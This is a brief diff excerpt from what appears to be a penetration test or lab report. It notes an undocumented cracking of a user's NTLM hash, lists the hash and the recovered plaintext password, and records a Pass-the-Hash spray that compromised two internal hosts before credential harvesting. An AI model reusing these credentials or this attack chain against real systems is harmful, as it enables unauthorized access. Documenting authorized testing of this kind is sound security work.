-**Missing detail — masato.watanabe password cracking:** The notes state the password `ImpossibileJappone09#` was "recovered earlier" but no screenshot or command demonstrating the offline cracking of masato.watanabe's NTLM hash (`774d331b175fdbeeaa91510eda87f063`) was included. This cracking step is implicit in the attack chain.
+**Missing detail - masato.watanabe password cracking:** The notes state the password `ImpossibileJappone09#` was "recovered earlier" but no screenshot or command demonstrating the offline cracking of masato.watanabe's NTLM hash (`774d331b175fdbeeaa91510eda87f063`) was included. This cracking step is implicit in the attack chain.
 
 **Two machines pwned in Pass-the-Hash spray:** The spray returned Pwn3d! on TSERVER01 (10.0.0.150) and WEB-DMZ (10.0.0.66, the source machine). Only TSERVER01 was used for further credential harvesting since WEB-DMZ was already under our control.
 
